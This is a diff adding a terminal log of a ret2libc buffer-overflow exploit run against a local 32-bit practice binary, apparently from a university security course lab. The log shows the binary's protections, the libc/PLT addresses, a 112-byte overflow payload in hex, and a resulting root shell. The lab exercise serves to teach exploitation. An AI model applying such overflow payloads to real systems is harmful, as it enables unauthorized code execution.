@@ -1,0 +1,29 @@
+$ python3 src/exp/ret2libc2_exp.py
+[*] '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2libc2'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+[*] target     = /mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2libc2
+[*] offset     = 0x70 (112)
+[*] gets@plt   = 0x8049050
+[*] system@plt = 0x8049070
+[*] .bss       = 0x804c040
+[*] buf2       = 0x804c060  （payload 中实际使用的 .bss 写入地址）
+[*] payload = 41414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141509004087090040860c0040860c00408
+[*] 栈布局: [112]=gets@plt  [116]=system@plt  [120]=buf2  [124]=buf2
+[x] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2libc2'
+[+] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2libc2': pid 1071
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 126B
+[+] Receiving all data: Done (126B)
+[*] Process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2libc2' stopped with exit code -11 (SIGSEGV) (pid 1071)
+RET2LIBC2 >_<
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_RET2LIBC2
+/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin
+[+] ret2libc2：gets 写入 "/bin/sh" 后 system(buf2) 拿到 shell：True
+[exit code: 0]
